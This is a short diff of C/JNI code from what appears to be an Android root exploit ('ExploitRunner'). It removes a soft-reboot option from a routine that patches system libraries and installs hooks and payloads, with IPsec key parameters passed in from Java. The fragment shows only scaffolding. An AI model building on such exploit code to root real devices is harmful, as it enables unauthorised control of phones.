@@ -61,7 +61,6 @@ static const char kCrashDump[] = "/apex/com.android.runtime/bin/crash_dump64";
 static const char kHzH4KoTarget[] = "/vendor/lib64/libstagefright_flacdec.so";
 static const off_t kHzH4KoTargetBytes = 106120;
 static char    *libcxx_ko_target;
-static uint8_t *libcxx_soft_reboot;
 
 /* SA parameters set by Java via nativeRunAll() before any patching. */
 static int      g_encap_port;
@@ -302,7 +301,6 @@ extern char libcxx_data[];
 extern uint32_t libcxx_len;
 extern char libcxx_first_inst_copy[];
 extern uint32_t libcxx_ko_target_off;
-extern uint32_t libcxx_soft_reboot_off;
 
 int find_hook_target(const char *lib, const char *sym,
                      uint64_t *hook, uint64_t *payload, uint32_t *first_insn,
@@ -702,7 +700,6 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
                                                jbyteArray aesCbcKey,
                                                jbyteArray hmacKey, jint icvLen,
                                                jint senderPort,
-                                               jboolean softReboot,
                                                jboolean fastMode) {
     struct Reporter ro = {.env = env, .obj = reporter_obj}, *reporter = &ro;
 
@@ -727,8 +724,6 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
         libcxx_ko_target[63] = '\0';
         (*env)->ReleaseStringUTFChars(env, koTargetPath, p);
     }
-    libcxx_soft_reboot = (uint8_t *)(libcxx_data + libcxx_soft_reboot_off);
-    *libcxx_soft_reboot = softReboot ? 1 : 0;
     g_fast_mode = fastMode ? 1 : 0;
 
     struct PatchRestore libcxx_r = {0};
